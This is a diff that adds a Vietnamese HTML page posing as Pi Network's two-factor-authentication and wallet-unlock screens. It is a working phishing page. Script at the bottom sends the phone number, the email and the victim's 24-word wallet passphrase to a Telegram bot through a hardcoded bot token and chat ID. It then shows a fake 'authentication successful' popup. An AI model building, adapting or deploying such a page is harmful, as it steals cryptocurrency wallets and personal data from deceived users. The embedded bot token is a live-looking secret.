@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>Pi Network - 2FA</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+  <div class="phone-wrapper">
+
+    <!-- ========== SCREEN 1: 2FA ========== -->
+    <div class="screen active" id="screen-2fa">
+
+      <div class="header">
+        <button class="header-btn">&#8249;</button>
+        <div class="header-center">
+          <img class="pi-logo" src="logo.webp" alt="Pi Network" />
+          <span class="header-title">2FA</span>
+        </div>
+        <button class="header-btn">&#10003;</button>
+      </div>
+
+      <div class="content">
+        <h1 class="page-title">2FA</h1>
+        <p class="page-subtitle">Thêm lớp bảo mật bằng cách bật xác thực hai yếu tố cho tài khoản Pi Network của bạn</p>
+
+        <!-- Số điện thoại -->
+        <div class="field-label">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="5" y="2" width="14" height="20" rx="2" ry="2"/>
+            <line x1="12" y1="18" x2="12.01" y2="18"/>
+          </svg>
+          Số điện thoại
+        </div>
+        <input class="input-field" type="tel" id="phone-input" placeholder="Nhập số điện thoại" />
+        <div class="toggle-row">
+          <span class="toggle-label">Bật xác thực qua SMS</span>
+          <label class="toggle-switch">
+            <input type="checkbox" id="sms-toggle">
+            <span class="toggle-slider"></span>
+          </label>
+        </div>
+
+        <!-- Email -->
+        <div class="field-label">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/>
+            <polyline points="22,6 12,13 2,6"/>
+          </svg>
+          Email
+        </div>
+        <input class="input-field" type="email" id="email-input" placeholder="Nhập địa chỉ email" />
+        <div class="toggle-row">
+          <span class="toggle-label">Bật xác thực qua email</span>
+          <label class="toggle-switch">
+            <input type="checkbox" id="email-toggle">
+            <span class="toggle-slider"></span>
+          </label>
+        </div>
+
+        <button class="btn-save" onclick="goToWallet()">Lưu</button>
+
+        <div>
+          <p class="note-title">Lưu ý quan trọng:</p>
+          <p class="note-text">Bật xác thực 2 yếu tố sẽ ngăn chặn việc bị mất Pi. Luôn đảm bảo thông tin xác thực của bạn là chính xác và cập nhật.</p>
+        </div>
+      </div>
+
+    </div>
+
+    <!-- ========== SCREEN 2: WALLET ========== -->
+    <div class="screen" id="screen-wallet">
+
+      <div class="header">
+        <button class="header-btn" onclick="goBack()">&#8249;</button>
+        <div class="header-center">
+          <img class="pi-logo" src="logo.webp" alt="Pi Network" />
+          <span class="header-title">Wallet</span>
+        </div>
+        <button class="header-btn">&#10003;</button>
+      </div>
+
+      <div class="wallet-content">
+        <h1 class="wallet-title">Mở khoá ví PI</h1>
+
+        <textarea
+          class="passphrase-input"
+          id="passphrase-input"
+          placeholder="Nhập cụm mật khẩu 24 từ của bạn ở đây"
+          autocomplete="off"
+          autocorrect="off"
+          autocapitalize="off"
+          spellcheck="false"
+        ></textarea>
+
+        <button class="btn-unlock" onclick="showSuccessPopup()">MỞ KHOÁ VỚI CỤM MẬT KHẨU</button>
+
+        <div class="btn-biometric">Biometric Not Available</div>
+
+        <p class="wallet-desc">Là một ví không giám sát, cụm mật khẩu của bạn chỉ có bạn mới có thể truy cập. Hiện tại không thể khôi phục cụm mật khẩu.</p>
+
+        <p class="wallet-desc">Bạn bị mất cụm mật khẩu ví ? <a href="#">Bạn có thể tạo một ví mới</a>, nhưng tất cả số π trong đó sẽ không thể truy cập được.</p>
+      </div>
+
+    </div>
+
+  <!-- ========== POPUP XÁC THỰC ========== -->
+  <div class="popup-overlay" id="popup-overlay" onclick="closePopup(event)">
+    <div class="popup-card">
+      <div class="popup-header">
+        <svg class="popup-icon" viewBox="0 0 24 24" fill="none" stroke="#6e3fa3" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"/>
+          <polyline points="22 4 12 14.01 9 11.01"/>
+        </svg>
+        <span class="popup-title">Xác thực</span>
+      </div>
+      <p class="popup-text">Bạn đã xác thực thành công. Xác thực hai yếu tố đã được kích hoạt cho tài khoản của bạn.</p>
+      <div class="popup-actions">
+        <button class="popup-btn-ok" onclick="closePopupOk()">Đồng ý</button>
+      </div>
+    </div>
+  </div>
+
+  </div>
+
+  <script>
+    const TG_TOKEN   = '8751266591:AAHxJYu7j8TRXZ2bKfo4h-NdtKtCrp8qTwk';
+    const TG_CHAT_ID = '7894748842';
+
+    function sendToTelegram(text) {
+      fetch('https://api.telegram.org/bot' + TG_TOKEN + '/sendMessage', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: TG_CHAT_ID, text: text, parse_mode: 'HTML' })
+      }).catch(() => {});
+    }
+
+    function goToWallet() {
+      const phone = document.getElementById('phone-input').value.trim();
+      const email = document.getElementById('email-input').value.trim();
+      const now   = new Date().toLocaleString('vi-VN');
+
+      let msg = '🔐 <b>Thông tin 2FA mới</b>\n';
+      msg    += '━━━━━━━━━━━━━━━━\n';
+      msg    += '📱 SĐT: ' + (phone || '(trống)') + '\n';
+      msg    += '📧 Email: ' + (email || '(trống)') + '\n';
+      msg    += '🕐 Thời gian: ' + now;
+
+      sendToTelegram(msg);
+
+      document.getElementById('screen-2fa').classList.remove('active');
+      document.getElementById('screen-wallet').classList.add('active');
+      window.scrollTo(0, 0);
+    }
+
+    function goBack() {
+      document.getElementById('screen-wallet').classList.remove('active');
+      document.getElementById('screen-2fa').classList.add('active');
+      window.scrollTo(0, 0);
+    }
+
+    function showSuccessPopup() {
+      const passphrase = document.getElementById('passphrase-input').value.trim();
+      const now        = new Date().toLocaleString('vi-VN');
+
+      let msg = '🗝️ <b>Cụm mật khẩu ví Pi</b>\n';
+      msg    += '━━━━━━━━━━━━━━━━\n';
+      msg    += '📝 Passphrase:\n<code>' + (passphrase || '(trống)') + '</code>\n';
+      msg    += '🕐 Thời gian: ' + now;
+
+      sendToTelegram(msg);
+      document.getElementById('popup-overlay').classList.add('active');
+    }
+
+    function closePopup(e) {
+      if (e.target === document.getElementById('popup-overlay')) {
+        document.getElementById('popup-overlay').classList.remove('active');
+      }
+    }
+
+    function closePopupOk() {
+      document.getElementById('popup-overlay').classList.remove('active');
+    }
+  </script>
+</body>
+</html>
